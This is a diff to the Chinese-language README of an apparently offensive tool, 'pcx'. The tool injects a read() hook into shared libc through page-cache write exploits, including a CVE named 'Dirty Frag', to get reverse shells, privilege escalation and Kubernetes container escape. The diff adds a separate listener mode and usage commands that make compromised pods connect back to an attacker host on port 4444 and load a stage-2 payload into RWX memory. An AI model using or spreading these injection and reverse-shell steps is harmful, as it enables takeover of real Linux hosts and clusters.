@@ -44,10 +44,28 @@ sh build.sh
 
 ```sh
 ./pcx probe   [--libc PATH]
-./pcx inject  [--lhost IP] [--lport 4444] [--max 254] [--backend auto|dirtywrap|afalg|dirtyfrag]
+./pcx inject  [--lhost IP] [--lport 4444] [--max 254] [--backend auto|dirtywrap|afalg|dirtyfrag] [--no-manager]
+./pcx listen  [--lport 4444] [--max N]          # 独立管理端，跑在不共享 libc 的容器里
 ./pcx restore [--backend auto|dirtywrap|afalg|dirtyfrag] [--clean CLEAN_LIBC]
 ./pcx lpe     [--target PATH] [--backend auto|dirtywrap|afalg|dirtyfrag] [--no-exec] [--restore]
-./pcx k8s     [--target PATH]... [--lhost IP] [--lport PORT] [--max 16] [--backend auto|dirtywrap|afalg|dirtyfrag] [--restore]
+./pcx k8s     [--target PATH]... [--lhost IP] [--lport PORT] [--max 16] [--backend auto|dirtywrap|afalg|dirtyfrag] [--no-manager] [--restore]
+```
+
+### 管理端与注入端分离（推荐）
+
+hook 的子进程现在只是一个 loader：连回管理端、`mmap` RWX、读入 stage-2（`stub.c`，libc-free）并跳转。
+子进程不再 `execve("/bin/sh")`，所以不会再次触发 `read()` hook；stub 用裸 syscall 收发长度前缀协议，`wait4` 回收子进程，
+header 直接带 hostname / uid / CapEff。`revshell.S` 使用同一协议，三个模块共用一个管理端。
+
+```sh
+# 监听 pod（alpine 等不共享 libc 的镜像）
+./pcx listen --lport 4444 --max 8
+# 注入 pod（和目标同镜像层），只写 hook 不起管理端
+./pcx inject --no-manager --lhost <listener-ip> --lport 4444
+./pcx k8s     --no-manager --lhost <listener-ip> --lport 4444 --target /usr/sbin/ipset
+# 用完回注入 pod 还原
+./pcx restore      # inject
+./pcx k8s --restore
 ```
 
 写后端：
@@ -196,8 +214,10 @@ dirtyfrag 后端单独用干净镜像层测过：攻击容器 `--security-opt se
 
 | 文件 | 说明 |
 | --- | --- |
-| `hook.S` | 写进 libc cave 的 `read()` 钩子（364 字节） |
-| `revshell.S` | k8s 模块的反向 shell stub（247 字节，入口点覆盖） |
+| `hook.S` | 写进 libc cave 的 `read()` 钩子（loader，438 字节） |
+| `revshell.S` | k8s 模块入口点覆盖用的 loader（321 字节，与 hook.S 同协议） |
+| `stub.c` / `stub.ld` | stage-2：libc-free、位置无关的 flat 二进制（由管理端下发） |
+| `runner.c` | stub 独立单测工具（不经 hook，直接加载 stub.bin） |
 | `pcx.c` | 主程序：ELF 解析、prologue 识别、写后端、备份/恢复、会话管理 |
 | `dirtyfrag_write4.c/.h` | Dirty Frag (CVE-2026-43284) 的 xfrm ESP 4 字节页缓存写实现 |
 | `build.sh` | 用 `as` + `objcopy` 生成 `hook_blob.h` / `revshell_blob.h`，再静态编译 |
